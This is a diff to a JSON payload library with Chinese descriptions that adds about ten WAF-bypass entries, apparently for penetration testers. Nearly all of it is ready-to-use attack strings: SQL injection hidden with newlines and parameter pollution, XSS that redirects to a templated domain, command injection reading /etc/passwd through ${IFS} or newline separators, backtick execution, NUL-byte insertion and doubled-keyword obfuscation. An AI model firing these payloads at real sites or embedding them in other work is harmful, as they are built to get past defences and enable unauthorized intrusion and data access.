@@ -157,6 +157,157 @@
       "vars": [],
       "risk": "low",
       "source": "通用测试方法"
+    },
+    {
+      "id": "waf-sqli-newline",
+      "title": "换行代替空格",
+      "category": "SQL 注入绕过",
+      "code": "1'%0aOR%0a1=1-- ",
+      "desc": "用换行分隔关键字，绕过按空格分词的正则规则。",
+      "tags": [
+        "waf",
+        "sqli",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-sqli-hpp",
+      "title": "HTTP 参数污染",
+      "category": "通用混淆",
+      "code": "id=1' AND 1=1-- &id=2",
+      "desc": "同名参数提交多次，前后端取值顺序不一致时，WAF 校验的值与实际执行的值不同。",
+      "tags": [
+        "waf",
+        "hpp",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-xss-location",
+      "title": "location 跳转代替弹窗",
+      "category": "XSS 绕过",
+      "code": "<svg/onload=location=//{{domain}}>",
+      "desc": "用跳转代替 alert 减少关键字命中，落地页可由自身控制。",
+      "tags": [
+        "waf",
+        "xss",
+        "bypass"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-xss-optional",
+      "title": "可选调用语法",
+      "category": "XSS 绕过",
+      "code": "<img src=x onerror=alert?.(1)>",
+      "desc": "用可选调用 ?. 规避对 alert( 的简单正则匹配，现代浏览器均支持。",
+      "tags": [
+        "waf",
+        "xss",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-cmd-newline",
+      "title": "换行分隔命令",
+      "category": "命令注入绕过",
+      "code": ";cat%0a/etc/passwd",
+      "desc": "换行在多数字符串处理中等价于命令分隔，绕过只识别 ; | & 的规则。",
+      "tags": [
+        "waf",
+        "cmd",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-cmd-ifs-brace",
+      "title": "IFS 花括号展开",
+      "category": "命令注入绕过",
+      "code": ";cat${IFS}/etc/passwd",
+      "desc": "用 ${IFS} 代替空格，与 $IFS$9 类似但写法不同，可绕过固定字符串匹配。",
+      "tags": [
+        "waf",
+        "cmd",
+        "ifs"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-cmd-backtick",
+      "title": "反引号执行",
+      "category": "命令注入绕过",
+      "code": "`whoami`",
+      "desc": "用反引号包裹命令，绕过只关注 ; | && 等分隔符的规则。",
+      "tags": [
+        "waf",
+        "cmd",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-generic-null",
+      "title": "NUL 字节插空",
+      "category": "通用混淆",
+      "code": "sel%00ect",
+      "desc": "在关键字中插入 NUL，部分解析器会截断或忽略，导致 WAF 与后端理解不一致。",
+      "tags": [
+        "waf",
+        "null",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-generic-double-write",
+      "title": "关键字双写",
+      "category": "通用混淆",
+      "code": "uniunionon seleselectct",
+      "desc": "双写关键字，部分替换逻辑只删一次，拼接后还原成完整关键字。",
+      "tags": [
+        "waf",
+        "double",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "waf-verify-ip",
+      "title": "源站直连对比",
+      "category": "验证方法",
+      "code": "源站直连 IP 与域名访问结果对比，确认拦截是否来自 WAF",
+      "desc": "绕过 CDN/WAF 直连源站，若源站正常而域名被拦，说明拦截由前置设备产生。",
+      "tags": [
+        "waf",
+        "verify"
+      ],
+      "vars": [],
+      "risk": "safe",
+      "source": "公开资料"
     }
   ]
 }
